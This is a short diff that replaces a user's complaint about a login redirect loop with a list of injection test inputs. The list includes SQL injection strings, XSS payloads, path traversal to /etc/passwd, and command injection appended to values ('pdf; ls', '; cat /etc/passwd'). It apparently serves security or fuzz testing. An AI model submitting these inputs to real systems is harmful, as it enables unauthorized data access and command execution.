@@ -1,3 +1,16 @@
-We are currently facing an issue with the application login. Today, we were only able to log in for about an hour. After that, when attempting to log in using the credentials, the application keeps redirecting back to the login page.
-
-Request you to kindly look into this and resolve it at the earliest.
+' OR '1'='1
+" OR 1=1--
+<script>alert(1)</script>
+../../../../etc/passwd
+pdf; ls
+pdf && whoami
+../../etc/passwd
+*.*'
+2025-01-01' OR '1'='1
+2025-01-01; cat /etc/passwd
+0000-00-00
+9999-12-31
+' OR 1=1--
+<img src=x onerror=alert(1)>
+../../../../etc/passwd
+.* (.*)
